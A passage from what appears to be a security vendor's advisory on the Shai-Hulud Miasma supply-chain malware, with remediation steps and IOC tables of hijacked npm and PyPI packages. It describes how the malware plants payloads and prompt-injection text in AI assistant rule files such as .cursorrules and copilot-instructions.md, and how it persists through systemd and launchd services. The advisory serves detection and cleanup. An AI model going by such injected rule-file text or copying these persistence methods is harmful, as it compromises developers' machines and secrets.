+<p>The persistence surface also expanded. In addition to the existing JavaScript and developer-tool hooks, the payload drops an encrypted <code>updater.py</code> script under <code>/tmp/update-&#x3C;random>/</code> and executes it through <code>bash</code>. Repository propagation now also injects <code>.cursor/rules/setup.mdc</code> and <code>.gemini/settings.json</code>, alongside the previously observed <code>.github/setup.js</code> and <code>.claude/settings.json</code> files.</p>
+<p>Another variant we analyzed, broadens this AI-tool targeting further. The hook-injection logic adds support for <code>cline</code>, <code>aider</code>, <code>tabby</code>, <code>amazonq</code>, <code>cody</code>, <code>bolt</code>, and <code>continue</code>, and expands configuration scanning to include <code>mcp.json</code> and <code>.aider.conf.yml</code>. The repository rule-file injection list also grows to include <code>.cursorrules</code>, <code>.windsurfrules</code>, <code>.cursor/rules/</code>, and <code>.github/copilot-instructions.md</code>, giving the malware more paths into AI assistant startup context and repository-level instructions.</p>
+<h2 id="how-did-jfrog-curation-protect-against-this-attack"><a href="#how-did-jfrog-curation-protect-against-this-attack" aria-hidden="true" tabindex="-1">How did JFrog Curation protect against this attack?</a></h2>
+<p>JFrog Curation customers using an immaturity policy were fully protected from this attack, as all of the hijacked packages were flagged in less than 24 hours. Curation has automatic compliance version selection (CVS) mechanism to ensure developer and CI/CD seamless fallback to compliant (non-malicious) versions.</p>
+<p>The full, updated list of relevant packages in this campaign is also available through the JFrog Catalog label - “Miasma: The Spreading Blight”</p>
+<p><img src="/img/RealTimePostImage/post/shai-hulud-miasma/image4.png"></p>
+<h2 id="remediation"><a href="#remediation" aria-hidden="true" tabindex="-1">Remediation</a></h2>
+<ul>
+<li>Identify projects, lockfiles, CI logs, package caches, and container images that installed any affected @redhat-cloud-services package version listed in the IOC section.  </li>
+<li>Remove compromised package versions with npm uninstall \&#x3C;package> and reinstall verified clean versions. Regenerate lockfiles from trusted metadata.  </li>
+<li>Temporarily use npm ci --ignore-scripts in CI where lifecycle scripts are not required, and quarantine newly published package versions until reviewed.  </li>
+<li>Isolate affected developer machines and CI/CD runners before revoking GitHub tokens, because token invalidation may trigger destructive persistence.  </li>
+<li>Preserve disk images, npm cache, shell history, process telemetry, CI logs, GitHub audit logs, and package publish history for forensics.  </li>
+<li>Stop and remove kitty-monitor persistence on Linux and macOS, including ~/.config/systemd/user/kitty-monitor.service, ~/.local/share/kitty/cat.py, and ~/Library/LaunchAgents/com.user.kitty-monitor.plist.  </li>
+<li>Stop and remove gh-token-monitor persistence, including ~/.config/gh-token-monitor/, ~/.local/bin/gh-token-monitor.sh, ~/.config/systemd/user/gh-token-monitor.service, and ~/Library/LaunchAgents/com.user.gh-token-monitor.plist.  </li>
+<li>Inspect developer-tool settings for injected hooks or folder-open tasks, especially .claude/settings.json, .claude/setup.mjs, .vscode/tasks.json, and ~/.config/index.js.  </li>
+<li>Review GitHub accounts and organizations for newly created public repositories with the description Miasma: The Spreading Blight, result files under results/, unexpected workflow changes, forced tag updates, and commits with messages such as chore: update dependencies, fix: ci, or IfYouInvalidateThisTokenItWillNukeTheComputerOfTheOwner.  </li>
+<li>Audit npm accounts and organizations for unexpected patch-version publishes, added preinstall scripts, added Bun dependencies, and root-level payload files.  </li>
+<li>Audit PyPI and RubyGems accounts for unexpected releases, injected <code>.pth</code> loaders, <code>ext/&#x3C;gem>/extconf.rb</code> files, bundled JavaScript payloads, and patch-version bumps.  </li>
+<li>Review SSH logs and remote hosts for unexpected <code>ai_setup.sh</code>, <code>ai_init.js</code>, or <code>/tmp/update-*</code> artifacts.  </li>
+<li>Inspect AI assistant rule and instruction files for injected payloads or prompt-injection text, including <code>.cursor/rules/setup.mdc</code>, <code>.cursorrules</code>, <code>.windsurfrules</code>, <code>.github/copilot-instructions.md</code>, <code>.gemini/settings.json</code>, <code>mcp.json</code>, and <code>.aider.conf.yml</code>.  </li>
+<li><strong>After persistence removal is verified</strong>, rotate GitHub tokens, npm tokens, GitHub Actions secrets, cloud credentials, Kubernetes service account tokens, Vault tokens, Docker credentials, SSH keys, password-manager credentials, and any secrets exposed to affected machines or runners.  </li>
+<li>Rebuild affected CI runners, containers, and developer workstations from clean images where compromise cannot be ruled out.</li>
+</ul>
+<h2 id="conclusions"><a href="#conclusions" aria-hidden="true" tabindex="-1">Conclusions</a></h2>
+<p>Shai-Hulud - Miasma is a continuation of the same supply-chain threat model, but with a new delivery shape and campaign marker. The payload does not only steal secrets from local files. It treats developer machines and CI/CD runners as launch points into GitHub, npm, cloud providers, Kubernetes, and downstream package consumers.</p>
+<p>The Red Hat namespace hijacking also shows why package reputation alone is not enough. These were legitimate-looking packages in a trusted scope, and the malicious behavior occurred before application code had to import them. Lifecycle scripts, newly published versions, and unexpected runtime dependencies remain critical inspection points.</p>
+<p>These malicious packages are detected by JFrog Xray and JFrog Curation.</p>
+<h2 id="iocs"><a href="#iocs" aria-hidden="true" tabindex="-1">IOCs</a></h2>
+<h3 id="affected-npm-packages"><a href="#affected-npm-packages" aria-hidden="true" tabindex="-1">Affected npm packages</a></h3>
+<table>
+<thead>
+<tr>
+<th align="left">Package</th>
+<th align="left">Xray ID</th>
+<th align="left">Versions</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td align="left">@redhat-cloud-services/chrome</td>
+<td align="left">XRAY-993950</td>
+<td align="left">2.3.4, 2.3.1, 2.3.2</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/compliance-client</td>
+<td align="left">XRAY-993937</td>
+<td align="left">4.0.3, 4.0.4, 4.0.6</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/config-manager-client</td>
+<td align="left">XRAY-993938</td>
+<td align="left">5.0.4, 5.0.5, 5.0.7</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/entitlements-client</td>
+<td align="left">XRAY-993945</td>
+<td align="left">4.0.11, 4.0.12, 4.0.14</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/eslint-config-redhat-cloud-services</td>
+<td align="left">XRAY-993941</td>
+<td align="left">3.2.2, 3.2.1, 3.2.4</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components</td>
+<td align="left">XRAY-993928</td>
+<td align="left">7.7.3, 7.7.2, 7.7.5</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-advisor-components</td>
+<td align="left">XRAY-993939</td>
+<td align="left">3.8.2, 3.8.4, 3.8.6</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-config</td>
+<td align="left">XRAY-993946</td>
+<td align="left">6.11.3, 6.11.4, 6.11.6</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-config-utilities</td>
+<td align="left">XRAY-993930</td>
+<td align="left">4.11.5, 4.11.3, 4.11.2</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-notifications</td>
+<td align="left">XRAY-993948</td>
+<td align="left">6.9.2, 6.9.3, 6.9.5</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-remediations</td>
+<td align="left">XRAY-993933</td>
+<td align="left">4.9.2, 4.9.3, 4.9.5</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-testing</td>
+<td align="left">XRAY-993935</td>
+<td align="left">1.2.1, 1.2.2, 1.2.4</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-translations</td>
+<td align="left">XRAY-993944</td>
+<td align="left">4.4.4, 4.4.2, 4.4.1</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/frontend-components-utilities</td>
+<td align="left">XRAY-993949</td>
+<td align="left">7.4.1, 7.4.2, 7.4.4</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/hcc-feo-mcp</td>
+<td align="left">XRAY-993926</td>
+<td align="left">0.3.1, 0.3.2, 0.3.4</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/hcc-kessel-mcp</td>
+<td align="left">XRAY-993925</td>
+<td align="left">0.3.1, 0.3.2, 0.3.4</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/hcc-pf-mcp</td>
+<td align="left">XRAY-993931</td>
+<td align="left">0.6.1, 0.6.2, 0.6.4</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/host-inventory-client</td>
+<td align="left">XRAY-993947</td>
+<td align="left">5.0.3, 5.0.4, 5.0.6</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/insights-client</td>
+<td align="left">XRAY-993943</td>
+<td align="left">4.0.4, 4.0.5, 4.0.7</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/integrations-client</td>
+<td align="left">XRAY-993922</td>
+<td align="left">6.0.4, 6.0.5, 6.0.7</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/javascript-clients-shared</td>
+<td align="left">XRAY-993923</td>
+<td align="left">2.0.11, 2.0.8, 2.0.9</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/notifications-client</td>
+<td align="left">XRAY-993942</td>
+<td align="left">6.1.4, 6.1.5, 6.1.7</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/patch-client</td>
+<td align="left">XRAY-993924</td>
+<td align="left">4.0.4, 4.0.5, 4.0.7</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/quickstarts-client</td>
+<td align="left">XRAY-993934</td>
+<td align="left">4.0.11, 4.0.12, 4.0.14</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/rbac-client</td>
+<td align="left">XRAY-993927</td>
+<td align="left">9.0.3, 9.0.4, 9.0.6</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/remediations-client</td>
+<td align="left">XRAY-993936</td>
+<td align="left">4.0.4, 4.0.5, 4.0.7</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/rule-components</td>
+<td align="left">XRAY-993929</td>
+<td align="left">4.7.2, 4.7.3, 4.7.5</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/sources-client</td>
+<td align="left">XRAY-993920</td>
+<td align="left">3.0.10, 3.0.11, 3.0.13</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/topological-inventory-client</td>
+<td align="left">XRAY-993940</td>
+<td align="left">3.0.10, 3.0.11, 3.0.13</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/tsc-transform-imports</td>
+<td align="left">XRAY-993932</td>
+<td align="left">1.2.2, 1.2.4, 1.2.6</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/types</td>
+<td align="left">XRAY-993921</td>
+<td align="left">3.6.1, 3.6.2, 3.6.4</td>
+</tr>
+<tr>
+<td align="left">@redhat-cloud-services/vulnerabilities-client</td>
+<td align="left">XRAY-994062</td>
+<td align="left">2.1.11, 2.1.8, 2.1.9</td>
+</tr>
+</tbody>
+</table>
+<h3 id="packages-using-the-bindinggyp-execution-method"><a href="#packages-using-the-bindinggyp-execution-method" aria-hidden="true" tabindex="-1">Packages using the binding.gyp execution method</a></h3>
+<table>
+<thead>
+<tr>
+<th align="left">Package</th>
+<th align="left">Xray ID</th>
+<th align="left">Versions</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td align="left"><code>@jagreehal/workflow</code></td>
+<td align="left">XRAY-995476</td>
+<td align="left">1.16.1</td>
+</tr>
+<tr>
+<td align="left"><code>@vapi-ai/server-sdk</code></td>
+<td align="left">XRAY-995473</td>
+<td align="left">0.11.1, 0.11.2, 1.2.1, 1.2.2</td>
+</tr>
+<tr>
+<td align="left"><code>ai-sdk-ollama</code></td>
+<td align="left">XRAY-995483</td>
+<td align="left">0.13.1, 1.1.1, 2.2.1, 3.8.5</td>
+</tr>
+<tr>
+<td align="left"><code>autotel</code></td>
+<td align="left">XRAY-995465</td>
+<td align="left">2.26.4, 3.4.3</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-adapters</code></td>
+<td align="left">XRAY-995501</td>
+<td align="left">0.3.5</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-audit</code></td>
+<td align="left">XRAY-995492</td>
+<td align="left">0.1.15</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-aws</code></td>
+<td align="left">XRAY-995487</td>
+<td align="left">0.13.10</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-backends</code></td>
+<td align="left">XRAY-995471</td>
+<td align="left">2.12.26</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-cli</code></td>
+<td align="left">XRAY-995508</td>
+<td align="left">0.8.14</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-cloudflare</code></td>
+<td align="left">XRAY-995479</td>
+<td align="left">2.18.16</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-devtools</code></td>
+<td align="left">XRAY-995469</td>
+<td align="left">0.1.1, 1.0.4, 2.1.1, 3.0.2, 4.0.1, 5.1.1, 6.1.2</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-drizzle</code></td>
+<td align="left">XRAY-995505</td>
+<td align="left">0.0.27</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-edge</code></td>
+<td align="left">XRAY-995503</td>
+<td align="left">3.16.13</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-eventcatalog</code></td>
+<td align="left">XRAY-995463</td>
+<td align="left">1.0.1, 2.0.1, 3.0.1, 4.0.2, 5.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-hono</code></td>
+<td align="left">XRAY-995499</td>
+<td align="left">0.4.26</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-mcp</code></td>
+<td align="left">XRAY-995511</td>
+<td align="left">0.1.14, 2.0.1, 3.0.1, 4.0.1, 5.0.1, 6.0.1, 7.0.1, 8.0.1, 9.0.1, 10.0.1, 11.0.1, 13.0.1, 14.0.1, 15.0.2, 16.0.1, 17.0.2, 18.0.1, 19.0.1, 20.0.1, 21.1.1, 22.0.1, 23.0.1, 24.0.1, 25.0.1, 26.0.2, 27.0.1, 28.0.3, 29.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-mcp-instrumentation</code></td>
+<td align="left">XRAY-995458</td>
+<td align="left">29.0.2, 30.0.5, 31.0.1, 32.0.1, 33.0.2, 34.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-mongoose</code></td>
+<td align="left">XRAY-995478</td>
+<td align="left">0.0.3, 1.0.2, 2.0.5, 3.0.1, 4.0.1, 5.0.2, 6.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-pact</code></td>
+<td align="left">XRAY-995462</td>
+<td align="left">0.2.2, 1.0.3</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-playwright</code></td>
+<td align="left">XRAY-995486</td>
+<td align="left">0.4.32</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-plugins</code></td>
+<td align="left">XRAY-995496</td>
+<td align="left">0.19.26</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-sentry</code></td>
+<td align="left">XRAY-995464</td>
+<td align="left">0.5.13</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-subscribers</code></td>
+<td align="left">XRAY-995504</td>
+<td align="left">4.1.1, 5.0.1, 6.0.1, 7.0.1, 8.0.1, 9.0.1, 10.0.1, 11.0.1, 12.0.1, 13.0.1, 14.1.1, 15.0.1, 16.0.2, 17.0.1, 18.0.3, 19.0.1, 20.0.1, 21.0.1, 22.0.2, 23.0.2, 24.0.1, 25.0.1, 26.0.1, 27.0.2, 28.0.2, 29.0.6, 30.0.4, 31.1.4</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-tanstack</code></td>
+<td align="left">XRAY-995470</td>
+<td align="left">1.13.27</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-terminal</code></td>
+<td align="left">XRAY-995491</td>
+<td align="left">2.1.1, 3.0.1, 4.0.2, 5.0.1, 6.0.3, 7.0.1, 8.0.1, 9.0.1, 10.0.2, 11.0.1, 12.0.1, 13.0.1, 14.0.1, 15.0.2, 16.0.2, 17.0.10, 18.0.4, 19.0.8, 20.0.2, 21.0.1, 22.0.2, 23.0.3</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-vitest</code></td>
+<td align="left">XRAY-995484</td>
+<td align="left">0.4.26</td>
+</tr>
+<tr>
+<td align="left"><code>autotel-web</code></td>
+<td align="left">XRAY-995475</td>
+<td align="left">1.12.2</td>
+</tr>
+<tr>
+<td align="left"><code>awaitly</code></td>
+<td align="left">XRAY-995494</td>
+<td align="left">1.33.3</td>
+</tr>
+<tr>
+<td align="left"><code>awaitly-analyze</code></td>
+<td align="left">XRAY-995510</td>
+<td align="left">0.24.2, 1.1.1, 2.0.1, 3.0.1, 4.0.1, 5.0.1, 6.0.1, 7.0.1, 8.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>awaitly-libsql</code></td>
+<td align="left">XRAY-995485</td>
+<td align="left">0.1.1, 1.0.1, 2.0.1, 3.0.1, 4.0.1, 5.0.1, 6.0.1, 7.0.1, 8.0.1, 9.0.1, 10.0.1, 11.0.1, 12.0.1, 13.0.1, 14.0.1, 15.0.1, 16.0.1, 17.0.1, 18.1.1, 19.0.1, 20.0.1, 21.0.1, 22.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>awaitly-mongo</code></td>
+<td align="left">XRAY-995477</td>
+<td align="left">0.1.1, 1.0.1, 2.0.1, 3.0.1, 4.0.1, 5.0.1, 6.0.1, 7.0.1, 8.0.1, 9.1.1, 10.0.1, 11.0.1, 12.0.1, 13.0.1, 14.0.1, 15.0.1, 16.0.1, 17.0.1, 18.0.1, 19.1.1, 20.0.1, 21.0.1, 22.0.1, 23.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>awaitly-postgres</code></td>
+<td align="left">XRAY-995481</td>
+<td align="left">0.1.1, 1.0.1, 2.0.1, 3.0.2, 4.0.1, 5.0.1, 6.0.1, 7.0.1, 8.0.1, 9.0.1, 10.0.1, 11.0.1, 12.0.1, 13.0.1, 14.0.1, 15.0.1, 16.0.1, 17.0.1, 18.0.1, 19.1.1, 20.0.1, 21.0.1, 22.0.1, 23.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>awaitly-visualizer</code></td>
+<td align="left">XRAY-995495</td>
+<td align="left">1.0.1, 2.0.2, 3.0.1, 4.0.1, 5.0.1, 6.0.1, 7.0.1, 8.0.1, 9.0.1, 10.0.1, 11.0.1, 12.0.1, 13.0.1, 14.0.1, 15.0.1, 16.0.1, 17.0.1, 18.1.1, 19.0.1, 20.0.2, 21.0.1, 22.0.2</td>
+</tr>
+<tr>
+<td align="left"><code>effect-analyzer</code></td>
+<td align="left">XRAY-995512</td>
+<td align="left">0.3.1</td>
+</tr>
+<tr>
+<td align="left"><code>eslint-plugin-awaitly</code></td>
+<td align="left">XRAY-995498</td>
+<td align="left">0.17.1, 1.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>eslint-plugin-executable-stories-jest</code></td>
+<td align="left">XRAY-995502</td>
+<td align="left">1.2.1, 2.1.8</td>
+</tr>
+<tr>
+<td align="left"><code>eslint-plugin-executable-stories-playwright</code></td>
+<td align="left">XRAY-995467</td>
+<td align="left">1.2.1, 2.1.8</td>
+</tr>
+<tr>
+<td align="left"><code>eslint-plugin-executable-stories-vitest</code></td>
+<td align="left">XRAY-995466</td>
+<td align="left">1.2.1, 2.1.8</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-cypress</code></td>
+<td align="left">XRAY-995489</td>
+<td align="left">3.1.1, 4.0.1, 5.0.1, 6.1.1, 7.0.3, 8.3.2</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-demo</code></td>
+<td align="left">XRAY-995482</td>
+<td align="left">0.1.11</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-formatters</code></td>
+<td align="left">XRAY-995506</td>
+<td align="left">0.11.2</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-init</code></td>
+<td align="left">XRAY-995461</td>
+<td align="left">0.1.2</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-jest</code></td>
+<td align="left">XRAY-995488</td>
+<td align="left">3.1.1, 4.0.1, 5.0.1, 6.1.1, 7.0.3, 8.3.2</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-mcp</code></td>
+<td align="left">XRAY-995459</td>
+<td align="left">0.3.3</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-playwright</code></td>
+<td align="left">XRAY-995493</td>
+<td align="left">3.1.1, 4.0.1, 5.0.1, 6.1.1, 7.0.3, 8.4.3</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-react</code></td>
+<td align="left">XRAY-995460</td>
+<td align="left">0.1.7</td>
+</tr>
+<tr>
+<td align="left"><code>executable-stories-vitest</code></td>
+<td align="left">XRAY-995468</td>
+<td align="left">2.0.1, 3.1.1, 4.0.1, 5.0.1, 6.1.1, 7.0.3, 8.3.3</td>
+</tr>
+<tr>
+<td align="left"><code>mountly</code></td>
+<td align="left">XRAY-995500</td>
+<td align="left">0.2.2</td>
+</tr>
+<tr>
+<td align="left"><code>mountly-tailwind</code></td>
+<td align="left">XRAY-995490</td>
+<td align="left">0.1.3</td>
+</tr>
+<tr>
+<td align="left"><code>node-env-resolver</code></td>
+<td align="left">XRAY-995509</td>
+<td align="left">6.5.1</td>
+</tr>
+<tr>
+<td align="left"><code>node-env-resolver-aws</code></td>
+<td align="left">XRAY-995497</td>
+<td align="left">9.1.2, 10.0.1, 11.0.1, 12.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>node-env-resolver-dotenvx</code></td>
+<td align="left">XRAY-995507</td>
+<td align="left">1.0.1, 2.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>node-env-resolver-nextjs</code></td>
+<td align="left">XRAY-995472</td>
+<td align="left">7.4.2</td>
+</tr>
+<tr>
+<td align="left"><code>node-env-resolver-vite</code></td>
+<td align="left">XRAY-995480</td>
+<td align="left">2.4.2</td>
+</tr>
+<tr>
+<td align="left"><code>wrangler-deploy</code></td>
+<td align="left">XRAY-995474</td>
+<td align="left">1.5.5</td>
+</tr>
+<tr>
+<td align="left"><code>@contaazul/n8n-nodes-contaazul</code></td>
+<td align="left">XRAY-995801</td>
+<td align="left">0.3.26</td>
+</tr>
+<tr>
+<td align="left"><code>@forjacms/analytics</code></td>
+<td align="left">XRAY-995799</td>
+<td align="left">1.8.4</td>
+</tr>
+<tr>
+<td align="left"><code>@forjacms/client</code></td>
+<td align="left">XRAY-995794</td>
+<td align="left">1.8.4</td>
+</tr>
+<tr>
+<td align="left"><code>@forjacms/sections</code></td>
+<td align="left">XRAY-995792</td>
+<td align="left">1.8.4</td>
+</tr>
+<tr>
+<td align="left"><code>@forjacms/sections-react</code></td>
+<td align="left">XRAY-995793</td>
+<td align="left">1.8.4</td>
+</tr>
+<tr>
+<td align="left"><code>create-cf-token</code></td>
+<td align="left">XRAY-995797</td>
+<td align="left">1.1.3, 1.1.2, 1.1.4</td>
+</tr>
+<tr>
+<td align="left"><code>creditcard.js</code></td>
+<td align="left">XRAY-995795</td>
+<td align="left">3.0.60, 2.1.8</td>
+</tr>
+<tr>
+<td align="left"><code>dbmux</code></td>
+<td align="left">XRAY-995796</td>
+<td align="left">1.0.5, 1.0.6, 2.2.4, 2.2.5</td>
+</tr>
+<tr>
+<td align="left"><code>discord-search</code></td>
+<td align="left">XRAY-995800</td>
+<td align="left">0.1.2, 0.1.1, 0.1.3</td>
+</tr>
+<tr>
+<td align="left"><code>github-archiver</code></td>
+<td align="left">XRAY-995798</td>
+<td align="left">1.5.5, 1.5.4, 1.5.6</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/cdk</code></td>
+<td align="left">XRAY-995883</td>
+<td align="left">4.71.2</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/cli</code></td>
+<td align="left">XRAY-995889</td>
+<td align="left">2.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/components</code></td>
+<td align="left">XRAY-995888</td>
+<td align="left">3.3.1</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/contentful</code></td>
+<td align="left">XRAY-995927</td>
+<td align="left">3.9.1</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/core</code></td>
+<td align="left">XRAY-995887</td>
+<td align="left">4.31.1</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/dsp</code></td>
+<td align="left">XRAY-995886</td>
+<td align="left">0.3.1</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/query</code></td>
+<td align="left">XRAY-995884</td>
+<td align="left">5.43.2</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/theming</code></td>
+<td align="left">XRAY-995882</td>
+<td align="left">2.7.1</td>
+</tr>
+<tr>
+<td align="left"><code>@ethlete/types</code></td>
+<td align="left">XRAY-995885</td>
+<td align="left">1.11.4</td>
+</tr>
+</tbody>
+</table>
+<h3 id="pypi-wave-packages"><a href="#pypi-wave-packages" aria-hidden="true" tabindex="-1">PyPI wave packages</a></h3>
+<p>The PyPI packages associated with the Hades wave are listed below.</p>
+<table>
+<thead>
+<tr>
+<th align="left">Package</th>
+<th align="left">Xray ID</th>
+<th align="left">Versions</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td align="left"><code>bramin</code></td>
+<td align="left">XRAY-997585</td>
+<td align="left">0.0.4, 0.0.3</td>
+</tr>
+<tr>
+<td align="left"><code>cmd2func</code></td>
+<td align="left">XRAY-997649</td>
+<td align="left">0.2.2, 0.2.3</td>
+</tr>
+<tr>
+<td align="left"><code>coolbox</code></td>
+<td align="left">XRAY-997645</td>
+<td align="left">0.4.1, 0.4.2</td>
+</tr>
+<tr>
+<td align="left"><code>dreamgen</code></td>
+<td align="left">XRAY-997836</td>
+<td align="left">1.8.1</td>
+</tr>
+<tr>
+<td align="left"><code>dynamo-release</code></td>
+<td align="left">XRAY-997642</td>
+<td align="left">1.5.4</td>
+</tr>
+<tr>
+<td align="left"><code>embiggen</code></td>
+<td align="left">XRAY-997826</td>
+<td align="left">0.11.97</td>
+</tr>
+<tr>
+<td align="left"><code>ensmallen</code></td>
+<td align="left">XRAY-997822</td>
+<td align="left">0.8.101</td>
+</tr>
+<tr>
+<td align="left"><code>executor-engine</code></td>
+<td align="left">XRAY-997644</td>
+<td align="left">0.3.5, 0.3.4</td>
+</tr>
+<tr>
+<td align="left"><code>executor-http</code></td>
+<td align="left">XRAY-997584</td>
+<td align="left">0.1.4, 0.1.3</td>
+</tr>
+<tr>
+<td align="left"><code>funcdesc</code></td>
+<td align="left">XRAY-997651</td>
+<td align="left">0.2.3, 0.2.2</td>
+</tr>
+<tr>
+<td align="left"><code>gpsea</code></td>
+<td align="left">XRAY-997821</td>
+<td align="left">0.9.14</td>
+</tr>
+<tr>
+<td align="left"><code>magique</code></td>
+<td align="left">XRAY-997648</td>
+<td align="left">0.6.8, 0.6.9</td>
+</tr>
+<tr>
+<td align="left"><code>magique-ai</code></td>
+<td align="left">XRAY-997643</td>
+<td align="left">0.4.4, 0.4.5</td>
+</tr>
+<tr>
+<td align="left"><code>mem8</code></td>
+<td align="left">XRAY-997832</td>
+<td align="left">6.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>mflux-streamlit</code></td>
+<td align="left">XRAY-997818</td>
+<td align="left">0.0.4, 0.0.3</td>
+</tr>
+<tr>
+<td align="left"><code>mrbios</code></td>
+<td align="left">XRAY-997586</td>
+<td align="left">0.1.1, 0.1.2</td>
+</tr>
+<tr>
+<td align="left"><code>napari-ufish</code></td>
+<td align="left">XRAY-997647</td>
+<td align="left">0.0.2, 0.0.3</td>
+</tr>
+<tr>
+<td align="left"><code>nhmpy</code></td>
+<td align="left">XRAY-997819</td>
+<td align="left">2.4.6, 2.4.7</td>
+</tr>
+<tr>
+<td align="left"><code>nucbox</code></td>
+<td align="left">XRAY-997142</td>
+<td align="left">0.1.3, 0.1.2</td>
+</tr>
+<tr>
+<td align="left"><code>okite</code></td>
+<td align="left">XRAY-997587</td>
+<td align="left">0.0.7, 0.0.8</td>
+</tr>
+<tr>
+<td align="left"><code>orchestr8-platform</code></td>
+<td align="left">XRAY-997828</td>
+<td align="left">3.3.2</td>
+</tr>
+<tr>
+<td align="left"><code>pantheon-agents</code></td>
+<td align="left">XRAY-997646</td>
+<td align="left">0.6.2, 0.6.1</td>
+</tr>
+<tr>
+<td align="left"><code>pantheon-toolsets</code></td>
+<td align="left">XRAY-997143</td>
+<td align="left">0.5.6, 0.5.5</td>
+</tr>
+<tr>
+<td align="left"><code>phenopacket-store-toolkit</code></td>
+<td align="left">XRAY-997825</td>
+<td align="left">0.1.7</td>
+</tr>
+<tr>
+<td align="left"><code>ppkt2synergy</code></td>
+<td align="left">XRAY-997820</td>
+<td align="left">0.1.1</td>
+</tr>
+<tr>
+<td align="left"><code>pyphetools</code></td>
+<td align="left">XRAY-997823</td>
+<td align="left">0.9.120</td>
+</tr>
+<tr>
+<td align="left"><code>ray-mcp-server</code></td>
+<td align="left">XRAY-997829</td>
+<td align="left">0.2.1</td>
+</tr>
+<tr>
+<td align="left"><code>rlask</code></td>
+<td align="left">XRAY-997827</td>
+<td align="left">3.1.5, 3.1.3, 3.1.4, 3.1.6, 3.1.7</td>
+</tr>
+<tr>
+<td align="left"><code>rsquests</code></td>
+<td align="left">XRAY-997817</td>
+<td align="left">2.34.3, 2.34.2</td>
+</tr>
+<tr>
+<td align="left"><code>spateo-release</code></td>
+<td align="left">XRAY-997141</td>
+<td align="left">1.1.2</td>
+</tr>
+<tr>
+<td align="left"><code>synago</code></td>
+<td align="left">XRAY-997588</td>
+<td align="left">0.1.1, 0.1.2</td>
+</tr>
+<tr>
+<td align="left"><code>tlask</code></td>
+<td align="left">XRAY-997824</td>
+<td align="left">3.1.3, 3.1.4</td>
+</tr>
+<tr>
